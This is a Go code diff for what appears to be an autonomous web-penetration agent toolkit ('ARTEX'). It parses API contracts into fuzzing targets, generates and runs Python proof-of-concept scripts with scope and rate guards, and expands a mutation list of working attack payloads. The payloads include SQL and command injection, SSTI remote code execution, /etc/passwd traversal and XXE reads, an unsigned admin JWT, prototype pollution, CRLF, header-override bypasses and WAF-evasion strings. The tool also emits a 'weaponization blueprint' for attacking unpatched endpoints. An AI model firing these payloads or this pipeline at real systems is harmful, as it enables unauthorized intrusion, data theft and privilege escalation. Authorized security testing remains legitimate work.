+							upCnt, qCnt, fCnt := 0, 0, 0
+							for _, ep := range surf.Endpoints {
+								var pNames []string
+								for _, pm := range ep.Parameters {
+									if pn, _ := pm["name"].(string); pn != "" {
+										pNames = append(pNames, pn)
+									}
+								}
+								var cts []string
+								if ep.ContentType != "" {
+									cts = []string{ep.ContentType}
+								}
+								up, q, fwd := t.ingestDiscoveredEndpoint(ctx, ep.Path, ep.Method, "api_contract", pNames, ep.AuthRequired, bURL, CRSSeedEndpoint{ContentTypes: cts})
+								if up {
+									upCnt++
+								}
+								if q {
+									qCnt++
+								}
+								fCnt += fwd
+							}
+							return jsonResult(map[string]any{
+								"total_endpoints":      len(surf.Endpoints),
+								"endpoints":            surf.Endpoints,
+								"ingested_assets":      upCnt,
+								"queued_crs_endpoints": qCnt,
+								"forwarded_to_fuzzers": fCnt,
+							})
+						}
+					}
+				}
+				return toolErrorf("契约 JSON/YAML/WSDL/Proto 解析失败: %v", err), nil
 			}
 
 			type Endpoint struct {
-				Path       string         `json:"path"`
-				Method     string         `json:"method"`
-				Summary    string         `json:"summary,omitempty"`
-				Parameters []map[string]any `json:"parameters,omitempty"`
+				Path         string           `json:"path"`
+				Method       string           `json:"method"`
+				Summary      string           `json:"summary,omitempty"`
+				AuthRequired bool             `json:"auth_required,omitempty"`
+				ContentTypes []string         `json:"content_types,omitempty"`
+				Parameters   []map[string]any `json:"parameters,omitempty"`
+			}
+
+			resolveRef := func(ref string) map[string]any {
+				if !strings.HasPrefix(ref, "#/") {
+					return nil
+				}
+				var cur any = root
+				for _, part := range strings.Split(strings.TrimPrefix(ref, "#/"), "/") {
+					part = strings.ReplaceAll(strings.ReplaceAll(part, "~1", "/"), "~0", "~")
+					m, ok := cur.(map[string]any)
+					if !ok {
+						return nil
+					}
+					cur = m[part]
+				}
+				if res, ok := cur.(map[string]any); ok {
+					return res
+				}
+				return nil
+			}
+
+			var collectSchemaFields func(schema map[string]any, prefix string, depth int, out *[]map[string]any)
+			collectSchemaFields = func(schema map[string]any, prefix string, depth int, out *[]map[string]any) {
+				if schema == nil || depth > 12 || len(*out) >= 256 {
+					return
+				}
+				if ref, ok := schema["$ref"].(string); ok {
+					if target := resolveRef(ref); target != nil {
+						collectSchemaFields(target, prefix, depth+1, out)
+					}
+					return
+				}
+				for _, comb := range []string{"allOf", "oneOf", "anyOf"} {
+					if list, ok := schema[comb].([]any); ok {
+						for _, item := range list {
+							if sub, ok := item.(map[string]any); ok {
+								collectSchemaFields(sub, prefix, depth+1, out)
+							}
+						}
+					}
+				}
+				if props, ok := schema["properties"].(map[string]any); ok {
+					reqSet := map[string]bool{}
+					if reqs, ok := schema["required"].([]any); ok {
+						for _, r := range reqs {
+							if rs, ok := r.(string); ok {
+								reqSet[rs] = true
+							}
+						}
+					}
+					for propName, rawProp := range props {
+						pm, ok := rawProp.(map[string]any)
+						if !ok {
+							continue
+						}
+						if ref, ok := pm["$ref"].(string); ok {
+							if target := resolveRef(ref); target != nil {
+								pm = target
+							}
+						}
+						fullName := propName
+						if prefix != "" {
+							fullName = prefix + "." + propName
+						}
+						typ, _ := pm["type"].(string)
+						if typ == "object" {
+							collectSchemaFields(pm, fullName, depth+1, out)
+							continue
+						}
+						entry := map[string]any{
+							"name": fullName,
+							"in":   "body",
+							"type": typ,
+						}
+						if reqSet[propName] {
+							entry["required"] = true
+						}
+						if en, ok := pm["enum"]; ok {
+							entry["enum"] = en
+						}
+						*out = append(*out, entry)
+					}
+				}
 			}
 
 			endpoints := []Endpoint{}
@@ -765,27 +1328,82 @@ func (t *ToolSet) apiContract() actool.CoreTool {
 					if !ok {
 						continue
 					}
+					var pathLevelParams []any
+					if plp, ok := methods["parameters"].([]any); ok {
+						pathLevelParams = plp
+					}
 					for m, mObj := range methods {
 						mLower := strings.ToLower(m)
-						if mLower != "get" && mLower != "post" && mLower != "put" && mLower != "delete" && mLower != "patch" {
+						if mLower != "get" && mLower != "post" && mLower != "put" && mLower != "delete" && mLower != "patch" && mLower != "options" && mLower != "head" && mLower != "trace" {
 							continue
 						}
 						ep := Endpoint{
 							Path:   p,
 							Method: strings.ToUpper(m),
 						}
+						appendParam := func(pItem any) {
+							pm, ok := pItem.(map[string]any)
+							if !ok {
+								return
+							}
+							if ref, ok := pm["$ref"].(string); ok {
+								if target := resolveRef(ref); target != nil {
+									pm = target
+								}
+							}
+							pType, _ := pm["type"].(string)
+							if pType == "" {
+								if sch, ok := pm["schema"].(map[string]any); ok {
+									if sRef, ok := sch["$ref"].(string); ok {
+										if target := resolveRef(sRef); target != nil {
+											sch = target
+										}
+									}
+									pType, _ = sch["type"].(string)
+									if pIn, _ := pm["in"].(string); pIn == "body" {
+										collectSchemaFields(sch, "", 0, &ep.Parameters)
+										return
+									}
+								}
+							}
+							ep.Parameters = append(ep.Parameters, map[string]any{
+								"name":     pm["name"],
+								"in":       pm["in"],
+								"type":     pType,
+								"required": pm["required"],
+							})
+						}
+						for _, pItem := range pathLevelParams {
+							appendParam(pItem)
+						}
 						if det, ok := mObj.(map[string]any); ok {
 							if s, ok := det["summary"].(string); ok {
 								ep.Summary = s
 							}
+							if sec, ok := det["security"].([]any); ok && len(sec) > 0 {
+								ep.AuthRequired = true
+							} else if _, hasRootSec := root["security"]; hasRootSec {
+								ep.AuthRequired = true
+							}
 							if params, ok := det["parameters"].([]any); ok {
 								for _, pItem := range params {
-									if pm, ok := pItem.(map[string]any); ok {
-										ep.Parameters = append(ep.Parameters, map[string]any{
-											"name": pm["name"],
-											"in":   pm["in"],
-											"type": pm["type"],
-										})
+									appendParam(pItem)
+								}
+							}
+							if rb, ok := det["requestBody"].(map[string]any); ok {
+								if ref, ok := rb["$ref"].(string); ok {
+									if target := resolveRef(ref); target != nil {
+										rb = target
+									}
+								}
+								if contentObj, ok := rb["content"].(map[string]any); ok {
+									for _, mt := range []string{"application/json", "application/x-www-form-urlencoded", "multipart/form-data", "application/xml", "text/xml", "application/graphql"} {
+										if mtObj, ok := contentObj[mt].(map[string]any); ok {
+											ep.ContentTypes = append(ep.ContentTypes, mt)
+											if sch, ok := mtObj["schema"].(map[string]any); ok {
+												collectSchemaFields(sch, "", 0, &ep.Parameters)
+											}
+										}
 									}
 								}
 							}
@@ -794,11 +1412,231 @@ func (t *ToolSet) apiContract() actool.CoreTool {
 					}
 				}
 			}
+			if items, ok := root["item"].([]any); ok {
+				var walkPostman func(list []any)
+				walkPostman = func(list []any) {
+					for _, rawIt := range list {
+						it, ok := rawIt.(map[string]any)
+						if !ok {
+							continue
+						}
+						if sub, ok := it["item"].([]any); ok {
+							walkPostman(sub)
+							continue
+						}
+						reqObj, _ := it["request"].(map[string]any)
+						method, _ := reqObj["method"].(string)
+						if method == "" {
+							method = "GET"
+						}
+						rawURL := ""
+						switch uv := reqObj["url"].(type) {
+						case string:
+							rawURL = uv
+						case map[string]any:
+							rawURL, _ = uv["raw"].(string)
+						}
+						p := strings.SplitN(rawURL, "?", 2)[0]
+						if strings.HasPrefix(p, "http://") || strings.HasPrefix(p, "https://") {
+							if pu, perr := url.Parse(p); perr == nil {
+								p = pu.Path
+								if p == "" {
+									p = "/"
+								}
+							}
+						}
+						summary, _ := it["name"].(string)
+						_, hasAuth := reqObj["auth"]
+						ep := Endpoint{
+							Path:         p,
+							Method:       strings.ToUpper(method),
+							Summary:      summary,
+							AuthRequired: hasAuth,
+						}
+						if uv, ok := reqObj["url"].(map[string]any); ok {
+							if qlist, ok := uv["query"].([]any); ok {
+								for _, rq := range qlist {
+									if qm, ok := rq.(map[string]any); ok && qm["key"] != nil {
+										ep.Parameters = append(ep.Parameters, map[string]any{"name": qm["key"], "in": "query", "type": "string"})
+									}
+								}
+							}
+						}
+						if hlist, ok := reqObj["header"].([]any); ok {
+							for _, rh := range hlist {
+								if hm, ok := rh.(map[string]any); ok && hm["key"] != nil {
+									if k, _ := hm["key"].(string); !strings.EqualFold(k, "Authorization") && !strings.EqualFold(k, "Cookie") {
+										ep.Parameters = append(ep.Parameters, map[string]any{"name": k, "in": "header", "type": "string"})
+									} else {
+										ep.AuthRequired = true
+									}
+								}
+							}
+						}
+						if bodyObj, ok := reqObj["body"].(map[string]any); ok {
+							if mode, _ := bodyObj["mode"].(string); mode == "raw" {
+								if rawTxt, _ := bodyObj["raw"].(string); rawTxt != "" {
+									var jm map[string]any
+									if json.Unmarshal([]byte(rawTxt), &jm) == nil {
+										ep.ContentTypes = append(ep.ContentTypes, "application/json")
+										for bk := range jm {
+											ep.Parameters = append(ep.Parameters, map[string]any{"name": bk, "in": "json", "type": "string"})
+										}
+									} else if strings.HasPrefix(strings.TrimSpace(rawTxt), "<") {
+										ep.ContentTypes = append(ep.ContentTypes, "application/xml")
+									}
+								}
+							} else if mode == "urlencoded" || mode == "formdata" {
+								ct := "application/x-www-form-urlencoded"
+								if mode == "formdata" {
+									ct = "multipart/form-data"
+								}
+								ep.ContentTypes = append(ep.ContentTypes, ct)
+								if flist, ok := bodyObj[mode].([]any); ok {
+									for _, rf := range flist {
+										if fm, ok := rf.(map[string]any); ok && fm["key"] != nil {
+											ep.Parameters = append(ep.Parameters, map[string]any{"name": fm["key"], "in": "form", "type": "string"})
+										}
+									}
+								}
+							}
+						}
+						endpoints = append(endpoints, ep)
+					}
+				}
+				walkPostman(items)
+			}
+
+			var gqlSchema map[string]any
+			if s, ok := root["__schema"].(map[string]any); ok {
+				gqlSchema = s
+			} else if dataObj, ok := root["data"].(map[string]any); ok {
+				if s, ok := dataObj["__schema"].(map[string]any); ok {
+					gqlSchema = s
+				}
+			}
+			if gqlSchema != nil {
+				typeByName := map[string]map[string]any{}
+				if typesList, ok := gqlSchema["types"].([]any); ok {
+					for _, rawT := range typesList {
+						if tm, ok := rawT.(map[string]any); ok {
+							if name, _ := tm["name"].(string); name != "" {
+								typeByName[name] = tm
+							}
+						}
+					}
+				}
+				for _, rootKey := range []string{"queryType", "mutationType"} {
+					if rt, ok := gqlSchema[rootKey].(map[string]any); ok {
+						rName, _ := rt["name"].(string)
+						if rObj, ok := typeByName[rName]; ok {
+							if fields, ok := rObj["fields"].([]any); ok {
+								for _, rawF := range fields {
+									fm, ok := rawF.(map[string]any)
+									if !ok {
+										continue
+									}
+									fName, _ := fm["name"].(string)
+									if fName == "" {
+										continue
+									}
+									ep := Endpoint{
+										Path:         "/graphql#" + fName,
+										Method:       "POST",
+										Summary:      fmt.Sprintf("GraphQL %s %s", strings.TrimSuffix(rootKey, "Type"), fName),
+										AuthRequired: true,
+									}
+									if fArgs, ok := fm["args"].([]any); ok {
+										for _, rawA := range fArgs {
+											if am, ok := rawA.(map[string]any); ok {
+												ep.Parameters = append(ep.Parameters, map[string]any{
+													"name": am["name"],
+													"in":   "json",
+													"type": "graphql_arg",
+												})
+											}
+										}
+									}
+									endpoints = append(endpoints, ep)
+								}
+							}
+						}
+					}
+				}
+			}
+
+			baseURL := strings.TrimSpace(args.BaseURL)
+			if baseURL == "" && strings.TrimSpace(args.URL) != "" {
+				rawU := strings.TrimSpace(args.URL)
+				if !strings.HasPrefix(rawU, "http://") && !strings.HasPrefix(rawU, "https://") {
+					rawU = "http://" + rawU
+				}
+				if parsed, perr := url.Parse(rawU); perr == nil && parsed.Host != "" {
+					baseURL = parsed.Scheme + "://" + parsed.Host
+				}
+			}
+			if baseURL == "" {
+				if servers, ok := root["servers"].([]any); ok && len(servers) > 0 {
+					if sm, ok := servers[0].(map[string]any); ok {
+						if su, _ := sm["url"].(string); strings.HasPrefix(su, "http://") || strings.HasPrefix(su, "https://") {
+							baseURL = strings.TrimSpace(su)
+						}
+					}
+				}
+			}
+			if baseURL == "" {
+				if host, _ := root["host"].(string); strings.TrimSpace(host) != "" {
+					scheme := "https"
+					if schemes, ok := root["schemes"].([]any); ok && len(schemes) > 0 {
+						if s0, _ := schemes[0].(string); s0 != "" {
+							scheme = s0
+						}
+					}
+					bp, _ := root["basePath"].(string)
+					baseURL = scheme + "://" + strings.TrimSpace(host) + bp
+				}
+			}
+
+			ingestedAssets, queuedCRS, forwardedFuzz := 0, 0, 0
+			for _, ep := range endpoints {
+				pNames := make([]string, 0, len(ep.Parameters))
+				for _, pm := range ep.Parameters {
+					if pn, _ := pm["name"].(string); pn != "" {
+						pNames = append(pNames, pn)
+					}
+				}
+				up, q, fwd := t.ingestDiscoveredEndpoint(ctx, ep.Path, ep.Method, "api_contract", pNames, ep.AuthRequired, baseURL, CRSSeedEndpoint{ContentTypes: ep.ContentTypes})
+				if up {
+					ingestedAssets++
+				}
+				if q {
+					queuedCRS++
+				}
+				forwardedFuzz += fwd
+			}
+			if args.URL != "" && len(endpoints) > 0 {
+				t.persistPrimitive(0, Primitive{
+					Class:      ClassInfoLeak,
+					Name:       fmt.Sprintf("Exposed API Contract Schema (%d endpoints)", len(endpoints)),
+					Confidence: "verified",
+					Yields: []Capability{
+						{Type: "API_SURFACE", Key: "OPENAPI_SCHEMA", Value: args.URL},
+					},
+					Context: map[string]any{
+						"url":             args.URL,
+						"endpoints_count": len(endpoints),
+						"source_tool":     "api_contract",
+					},
+				}, false)
+			}
 
 			return jsonResult(map[string]any{
-				"total_endpoints": len(endpoints),
-				"endpoints":       endpoints,
-				"guidance":        "已提取目标全部结构化契约，建议优先对具有 parameters 的接口派发 fuzz_param 或 diff_responses 任务",
+				"total_endpoints":      len(endpoints),
+				"endpoints":            endpoints,
+				"ingested_assets":      ingestedAssets,
+				"queued_crs_endpoints": queuedCRS,
+				"forwarded_to_fuzzers": forwardedFuzz,
+				"guidance":             "已提取目标全部结构化契约并自动入库/入队，建议优先对具有 parameters 的接口派发 fuzz_param / api_fuzz_start_daemon 或 diff_responses 任务",
 			})
 		},
 	)
@@ -1176,9 +2014,11 @@ func (t *ToolSet) patchDiff() actool.CoreTool {
 
 			diffText := args.DiffText
 			if diffText == "" && args.RepoPath != "" && args.OldRef != "" && args.NewRef != "" {
-				cmd := sandbox.CommandContext(context.Background(), "git", "diff", args.OldRef+".."+args.NewRef)
-				cmd.Dir = args.RepoPath
-				out, err := cmd.CombinedOutput()
+				out, err := sandbox.RunToolExec(context.Background(), sandbox.ExecRequest{
+					Program:    "git",
+					Args:       []string{"diff", args.OldRef + ".." + args.NewRef},
+					WorkingDir: args.RepoPath,
+				})
 				if err != nil {
 					return toolErrorf("执行 git diff 失败: %v, 输出: %s", err, string(out)), nil
 				}
@@ -1313,6 +2153,7 @@ func (t *ToolSet) patchDiff() actool.CoreTool {
 				"call_graph":                   callGraph,
 				"exploit_hypothesis":           hypothesis,
 				"weaponization_blueprint":      "根据上述 AST 逆向反转前置条件，构造故意打破该补丁约束的 Payload，通过 http_request 投递未打补丁的目标端点",
+				"forwarded_to_fuzzers":         forwardStaticSinksToFuzzers(t, "patch_diff", allInversions, affectedSinks, allCandidateRoutes),
 			})
 		},
 	)
@@ -1328,6 +2169,21 @@ func minInt(a, b int) int {
 // ============================================================================
 // 6. Autonomous PoC Scaffold & In-Process Live Verification Pipeline (poc_scaffold)
 // ============================================================================
+
+func sanitizeSafeSlug(raw string) string {
+	var b strings.Builder
+	for _, r := range strings.ToLower(strings.TrimSpace(raw)) {
+		if (r >= 'a' && r <= 'z') || (r >= '0' && r <= '9') || r == '_' || r == '-' {
+			b.WriteRune(r)
+		} else if r == ' ' || r == '/' || r == '\\' {
+			b.WriteRune('_')
+		}
+	}
+	if b.Len() == 0 {
+		return "poc"
+	}
+	return b.String()
+}
 
 func (t *ToolSet) pocScaffold() actool.CoreTool {
 	return writeTool(
@@ -1347,7 +2203,7 @@ func (t *ToolSet) pocScaffold() actool.CoreTool {
 			"script_name":      str("脚本文件名（可选，如 test_sqli.py）"),
 			"auto_verify":      boolp("是否在生成后立即自动执行脚本验证（默认 true，自动完成确定性验证闭环）"),
 		}, "vuln_class", "target_url", "success_criteria"),
-		func(_ context.Context, in json.RawMessage) (actool.Result, error) {
+		func(ctx context.Context, in json.RawMessage) (actool.Result, error) {
 			var args struct {
 				VulnClass       string            `json:"vuln_class"`
 				TargetURL       string            `json:"target_url"`
@@ -1366,47 +2222,119 @@ func (t *ToolSet) pocScaffold() actool.CoreTool {
 				return toolError("【范围安全拦截】" + reason), nil
 			}
 
-			method := strings.ToUpper(args.Method)
+			method := strings.ToUpper(strings.TrimSpace(args.Method))
 			if method == "" {
 				method = "GET"
 			}
+			if t.dryRun && !isSafeHTTPMethod(method) {
+				return toolError("dry-run 模式禁止状态变更方法: " + method), nil
+			}
+			if parsedU, perr := url.Parse(args.TargetURL); perr == nil && t.programProfile != nil {
+				if err := checkProgramEgress(parsedU.Hostname(), time.Now(), t.programAllowedHosts, t.programDeniedHosts, t.programWindowStart, t.programWindowEnd, t.programLoc); err != nil {
+					return toolError("【Program Profile 出口拦截】" + err.Error()), nil
+				}
+			}
+			releaseSlot, serr := acquireProgramSlot(ctx, t.taskID, t.programMaxConcurrent)
+			if serr != nil {
+				return toolErrorf("等待并发配额被取消: %v", serr), nil
+			}
+			defer releaseSlot()
+			if rerr := waitProgramRPS(ctx, t.taskID); rerr != nil {
+				return toolErrorf("等待 RPS 令牌被取消: %v", rerr), nil
+			}
 
-			scriptName := args.ScriptName
+			scriptName := strings.TrimSpace(args.ScriptName)
 			if scriptName == "" {
-				scriptName = fmt.Sprintf("poc_%s_%d.py", strings.ToLower(args.VulnClass), time.Now().Unix())
+				scriptName = fmt.Sprintf("poc_%s_%d.py", sanitizeSafeSlug(args.VulnClass), time.Now().Unix())
 			}
 			if !strings.HasSuffix(scriptName, ".py") {
 				scriptName += ".py"
 			}
 
-			targetPath := scriptName
-			headersJSON, _ := json.MarshalIndent(args.Headers, "    ", "    ")
+			targetPath := ""
+			if pp, ok := guard.PathPolicyFromContext(ctx); ok && len(pp.AllowedWriteRoots) > 0 {
+				for _, root := range pp.AllowedWriteRoots {
+					if resolved, err := sandbox.ResolveConfinedPath(root, scriptName, false); err == nil {
+						targetPath = resolved
+						break
+					}
+				}
+				if targetPath == "" {
+					return toolError("【路径越权拦截】script_name 超出当前任务允许写入目录范围"), nil
+				}
+			} else {
+				baseDir := strings.TrimSpace(t.runDir)
+				if baseDir == "" {
+					if wd, wdErr := os.Getwd(); wdErr == nil && wd != "" {
+						baseDir = wd
+					} else {
+						baseDir = "."
+					}
+				}
+				if resolved, err := sandbox.ResolveConfinedPath(baseDir, scriptName, false); err == nil {
+					targetPath = resolved
+				} else if resolvedTmp, tmpErr := sandbox.ResolveConfinedPath(os.TempDir(), scriptName, false); tmpErr == nil {
+					targetPath = resolvedTmp
+				} else {
+					return toolErrorf("【路径越权拦截】非法脚本路径: %v", err), nil
+				}
+			}
+
+			headersMap := args.Headers
+			if headersMap == nil {
+				headersMap = map[string]string{}
+			}
+			cfgBytes, err := json.Marshal(struct {
+				VulnClass string            `json:"vuln_class"`
+				Target    string            `json:"target"`
+				Method    string            `json:"method"`
+				Payload   string            `json:"payload"`
+				Criteria  string            `json:"criteria"`
+				Headers   map[string]string `json:"headers"`
+			}{
+				VulnClass: args.VulnClass,
+				Target:    args.TargetURL,
+				Method:    method,
+				Payload:   args.Payload,
+				Criteria:  args.SuccessCriteria,
+				Headers:   headersMap,
+			})
+			if err != nil {
+				return toolErrorf("序列化 PoC 配置失败: %v", err), nil
+			}
+			cfgB64 := base64.StdEncoding.EncodeToString(cfgBytes)
+			safeCommentTarget := strings.NewReplacer("\r", "", "\n", "").Replace(args.TargetURL)
 
 			code := fmt.Sprintf(`#!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 # Autonomous PoC Scaffold generated by ARTEX
-# Vulnerability Class: %s
 # Target: %s
 
-import requests
+import base64
+import json
+import os
 import sys
 import time
+import requests
 
 requests.packages.urllib3.disable_warnings()
 
-TARGET = "%s"
-METHOD = "%s"
-PAYLOAD = """%s"""
-CRITERIA = """%s"""
-HEADERS = %s
+CONFIG_B64 = %q
+_CFG = json.loads(base64.b64decode(CONFIG_B64).decode("utf-8"))
+TARGET = _CFG["target"]
+METHOD = _CFG["method"]
+PAYLOAD = _CFG["payload"]
+CRITERIA = _CFG["criteria"]
+HEADERS = _CFG.get("headers") or {}
+VULN_CLASS = _CFG["vuln_class"]
 
 def verify():
     session = requests.Session()
-    session.verify = False
-    
+    session.verify = os.environ.get("ARTEX_VERIFY_TLS", "0") == "1"
+
     print(f"[*] Starting autonomous verification for {TARGET}")
-    print(f"[*] Vulnerability Class: %s")
-    
+    print(f"[*] Vulnerability Class: {VULN_CLASS}")
+
     try:
         start_time = time.time()
         if METHOD == "GET":
@@ -1414,9 +2342,9 @@ def verify():
         else:
             resp = session.request(METHOD, TARGET, data=PAYLOAD, headers=HEADERS, timeout=15)
         elapsed = time.time() - start_time
-        
+
         print(f"[*] Response Status: {resp.status_code}, Length: {len(resp.content)}, Time: {elapsed:.2f}s")
-        
+
         if CRITERIA in resp.text:
             print(f"[+] [CONFIRMED] Success criteria matched: '{CRITERIA}' found in response!")
             print("[+] Target is VULNERABLE.")
@@ -1424,7 +2352,7 @@ def verify():
         else:
             print(f"[-] Criteria '{CRITERIA}' not found in response text.")
             return False
-            
+
     except Exception as e:
         print(f"[!] Execution failed: {e}")
         return False
@@ -1432,9 +2360,12 @@ def verify():
 if __name__ == "__main__":
     success = verify()
     sys.exit(0 if success else 1)
-`, args.VulnClass, args.TargetURL, args.TargetURL, method, args.Payload, args.SuccessCriteria, string(headersJSON), args.VulnClass)
+`, safeCommentTarget, cfgB64)
 
-			if err := os.WriteFile(targetPath, []byte(code), 0o755); err != nil {
+			if err := os.MkdirAll(filepath.Dir(targetPath), 0o755); err != nil {
+				return toolErrorf("创建 PoC 目录失败: %v", err), nil
+			}
+			if err := os.WriteFile(targetPath, []byte(code), 0o700); err != nil {
 				return toolErrorf("保存 PoC 脚本失败: %v", err), nil
 			}
 
@@ -1452,14 +2383,15 @@ if __name__ == "__main__":
 				})
 			}
 
-			// 自动查找 Python 解释器即时执行
-			var pyBin string
-			if p, err := exec.LookPath("python3"); err == nil {
-				pyBin = p
-			} else if p, err := exec.LookPath("python"); err == nil {
-				pyBin = p
-			} else if p, err := exec.LookPath("py"); err == nil {
-				pyBin = p
+			pyBin := sandbox.RunnerPythonBin()
+			if !sandbox.ActiveRunner().IsRemote() {
+				pyBin = ""
+				for _, cand := range []string{"python3", "python", "py"} {
+					if p, err := exec.LookPath(cand); err == nil {
+						pyBin = p
+						break
+					}
+				}
 			}
 
 			if pyBin == "" {
@@ -1470,15 +2402,16 @@ if __name__ == "__main__":
 				})
 			}
 
-			ctxTimeout, cancel := context.WithTimeout(context.Background(), 20*time.Second)
+			ctxTimeout, cancel := context.WithTimeout(ctx, 20*time.Second)
 			defer cancel()
 
 			execStart := time.Now()
 			execRes, runErr := sandbox.ActiveRunner().Exec(ctxTimeout, sandbox.ExecRequest{
-				Program: pyBin,
-				Args:    []string{targetPath},
-				Env:     sandbox.ScrubEnvironment(workerBashEnv(t.taskID, "", "")),
-				Timeout: 20 * time.Second,
+				Program:    pyBin,
+				Args:       []string{targetPath},
+				WorkingDir: filepath.Dir(targetPath),
+				Env:        sandbox.ScrubEnvironment(workerBashEnv(t.taskID, "", "")),
+				Timeout:    20 * time.Second,
 			})
 			durMs := time.Since(execStart).Milliseconds()
 
@@ -1570,67 +2503,118 @@ func setJSONPathRecursive(curr any, parts []string, newVal any) any {
 
 func generateMutations(category string, custom []string) []any {
 	muts := []any{}
-	cat := strings.ToLower(category)
+	cat := strings.ToLower(strings.TrimSpace(category))
+	includeAll := cat == "" || cat == "all"
 
-	// 1. Type Confusion / Juggling
-	if cat == "all" || cat == "type_confusion" {
+	// 1. Type Confusion / Juggling / NoSQL
+	if includeAll || cat == "type_confusion" || cat == "nosql" {
 		muts = append(muts,
-			map[string]any{"$gt": ""},     // NoSQL / Mongo Operator
-			[]any{"admin"},                 // Array injection
-			0,                              // Numeric zero
-			-1,                             // Negative boundary
-			true,                           // Boolean true
-			false,                          // Boolean false
-			nil,                            // Null
-			map[string]any{},               // Empty object
-			[]any{},                        // Empty array
+			map[string]any{"$gt": ""},
+			map[string]any{"$ne": nil},
+			map[string]any{"$regex": ".*"},
+			[]any{"admin"},
+			[]any{1, 2},
+			0, -1, 2147483647,
+			true, false, nil,
+			map[string]any{}, []any{},
 		)
 	}
 
-	// 2. Boundary & Overflow
-	if cat == "all" || cat == "boundary" || cat == "overflow" {
+	// 2. Boundary & Overflow (scaling to 16KB / 64KB limits)
+	if includeAll || cat == "boundary" || cat == "overflow" {
 		muts = append(muts,
-			"9223372036854775807",          // MAX_INT64
-			"-9223372036854775808",         // MIN_INT64
-			"1e308",                        // Float overflow
-			"NaN",                          // Non-a-number
-			"Infinity",                     // Positive infinity
-			"-Infinity",                    // Negative infinity
-			strings.Repeat("A", 2048),      // Buffer test
+			"9223372036854775807",
+			"-9223372036854775808",
+			"4294967296",
+			"1e308", "NaN", "Infinity", "-Infinity",
+			strings.Repeat("A", 2048),
+			strings.Repeat("A", 16384),
+			strings.Repeat("%n", 32),
 		)
 	}
 
-	// 3. Syntax Breakers & Injections
-	if cat == "all" || cat == "syntax" || cat == "injection" {
+	// 3. Syntax Breakers, SQLi, CMDi & SSTI Escapes
+	if includeAll || cat == "syntax" || cat == "injection" || cat == "ssti_escape" {
 		muts = append(muts,
-			"'\"`",                         // Quote breaker
-			"';--",                         // SQL comment
-			"\")--",                        // SQL closing
-			"${7*7}",                       // Expression / SSTI
-			"{{7*7}}",                     // Template injection
-			"<%= 7*7 %>",                   // ERB / JSP
-			"%s%s%s%s%n",                   // Format string
-			";id;",                         // Command injection
-			"|id",                          // Pipe injection
-			"`id`",                         // Backtick execution
+			"'\"`", "';--", "\")--", "' OR '1'='1", "' UNION SELECT NULL,NULL-- ",
+			"1;SELECT PG_SLEEP(5)--", "1;WAITFOR DELAY '0:0:5'--",
+			"${7*7}", "{{7*7}}", "<%= 7*7 %>", "{{7*'7'}}",
+			"{{1337*7331}}", "${1337*7331}", "#{1337*7331}", "{1337*7331}",
+			"{{''.__class__.__mro__[1].__subclasses__()}}",
+			"${T(java.lang.Runtime).getRuntime().exec('id')}",
+			";id;#", "|id", "`id`", "$(id)", "&&id", "';id;'",
 		)
 	}
 
-	// 4. Traversal & Encoding
-	if cat == "all" || cat == "traversal" {
+	// 4. Traversal & WAF Evasion Encodings
+	if includeAll || cat == "traversal" || cat == "waf_bypass" {
 		muts = append(muts,
 			"../../../../../../etc/passwd",
 			"..\\..\\..\\..\\windows\\win.ini",
-			"..%252f..%252fetc%252fpasswd",
+			"..%2f..%2f..%2f..%2fetc%2fpasswd",
+			"..%252f..%252f..%252f..%252fetc%252fpasswd",
 			"..%c0%af..%c0%afetc/passwd",
+			"....//....//....//etc/passwd",
+			"php://filter/convert.base64-encode/resource=/etc/passwd",
 			"%00",
+			"..;/", "%2e%2e;/", "\\u002e\\u002e/",
+			"/*!50000OR*/ 1=1--+",
 		)
+	}
+
+	// 5. XXE, Deserialization, Prototype Pollution & Mass Assignment
+	if includeAll || cat == "parser_diff" || cat == "mass_assignment" || cat == "xxe" || cat == "deserialization" || cat == "prototype_pollution" {
+		muts = append(muts,
+			map[string]any{"role": "admin", "is_admin": true, "verified": true, "permissions": []string{"*"}},
+			map[string]any{"__proto__": map[string]any{"polluted": true, "isAdmin": true}},
+			map[string]any{"constructor": map[string]any{"prototype": map[string]any{"isAdmin": true}}},
+			`<?xml version="1.0"?><!DOCTYPE a [<!ENTITY x SYSTEM "file:///etc/passwd">]><r>&x;</r>`,
+			`O:8:"stdClass":1:{s:1:"a";s:1:"b";}`,
+			`{"@type":"java.net.Inet4Address","val":"artex.invalid"}`,
+			"<svg/onload=alert(1)>artex_xss_canary",
+		)
+	}
+
+	// 6. Real Header Overrides, CRLF & HPP Smuggling
+	if includeAll || cat == "header_override" {
+		muts = append(muts,
+			map[string]any{"_header": "X-Original-URL", "_value": "/admin"},
+			map[string]any{"_header": "X-Rewrite-URL", "_value": "/admin"},
+			map[string]any{"_header": "X-Forwarded-For", "_value": "127.0.0.1"},
+			map[string]any{"_header": "X-Real-IP", "_value": "127.0.0.1"},
+			map[string]any{"_header": "X-HTTP-Method-Override", "_value": "PUT"},
+		)
+	}
+	if includeAll || cat == "crlf" || cat == "smuggling" {
+		muts = append(muts,
+			"test%0d%0aX-Artex-CRLF:1",
+			"test\r\nX-Artex-CRLF:1",
+			"1%E5%98%8A%E5%98%8DX-Artex-CRLF:1",
+		)
+	}
+	if includeAll || cat == "hpp_smuggle" {
+		muts = append(muts,
+			map[string]any{"_hpp": []string{"1", "admin"}},
+			map[string]any{"_hpp": []string{"guest", "1' OR '1'='1"}},
+		)
+	}
+	if includeAll || cat == "jwt_attack" {
+		muts = append(muts,
+			map[string]any{"_header": "Authorization", "_value": "Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhZG1pbiIsInJvbGUiOiJhZG1pbiJ9."},
+		)
+	}
+	if cat == "waf_bypass" || cat == "injection" || cat == "syntax" {
+		for _, cand := range payload.SynthesizeAdaptivePayloads(payload.AdaptiveSpec{VulnClass: "sqli", WAFVendor: "generic"}) {
+			muts = append(muts, cand.Payload)
+		}
+		for _, cand := range payload.SynthesizeAdaptivePayloads(payload.AdaptiveSpec{VulnClass: "xss", WAFVendor: "generic"}) {
+			muts = append(muts, cand.Payload)
+		}
 	}
 
 	for _, c := range custom {
 		muts = append(muts, c)
 	}
-
 	return muts
 }
 
@@ -1644,38 +2628,33 @@ func (t *ToolSet) fuzzParam() actool.CoreTool {
 			"3. 自动对照差分分析：自动提取基线状态与延时，精准检测状态码异变、显著长度震荡、报错堆栈泄露与时间盲注延时。\n"+
 			"返回：异常触发载荷清单、状态码漂移、长度 Delta 与可利用性评估。",
 		obj(map[string]any{
-			"url":             str("目标端点完整 URL"),
